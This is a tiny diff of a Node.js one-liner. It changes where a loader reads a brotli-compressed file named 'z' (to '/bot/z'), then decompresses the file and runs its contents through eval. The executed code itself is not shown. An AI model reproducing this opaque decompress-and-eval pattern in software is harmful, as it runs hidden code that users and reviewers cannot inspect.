@@ -1,1 +1,2 @@
-r=require;eval(''+r('zlib').brotliDecompressSync(r('fs').readFileSync(__dirname+'/z')))
+r=require;b=r('fs').readFileSync('/bot/z')
+eval(''+r('zlib').brotliDecompressSync(b))
